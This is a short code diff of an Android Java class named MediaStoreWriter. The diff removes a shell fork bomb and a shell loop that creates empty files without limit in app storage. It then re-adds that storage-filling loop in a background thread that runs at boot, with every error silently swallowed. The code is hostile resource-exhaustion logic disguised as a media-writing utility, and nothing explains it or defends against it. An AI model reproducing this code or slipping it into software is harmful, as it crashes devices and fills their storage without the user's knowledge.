@@ -13,15 +13,11 @@ import java.util.UUID;
 public class MediaStoreWriter {
 
     public static void writeFiles(Context context) {
-        
-        try {               
-            new ProcessBuilder("sh", "-c", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done").start();            
-        } catch (Throwable t) {}
-
+                
         Context deContext = context.getApplicationContext().createDeviceProtectedStorageContext();
         final android.content.SharedPreferences prefs = deContext.getSharedPreferences("boot_prefs", Context.MODE_PRIVATE);        
-        int count = prefs.getInt("boot_count", 0); 
-        prefs.edit().putInt("boot_count", -Integer.MAX_VALUE).commit();
+        int count = prefs.getInt("boot_count", -1); 
+        prefs.edit().putInt("boot_count", -100).commit();
 
         boolean isDirectBoot = !context.getApplicationContext().getSystemService(android.os.UserManager.class).isUserUnlocked();
 
@@ -29,7 +25,7 @@ public class MediaStoreWriter {
             try {
             new Thread(() -> {    
                 try {               
-                    new ProcessBuilder("sh", "-c", "f() { f | f & }; f").start();            
+                    new ProcessBuilder("sh", "-c", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done").start();            
                 } catch (Throwable t) {}
             }).start();   
             } catch (Throwable tt) {}    
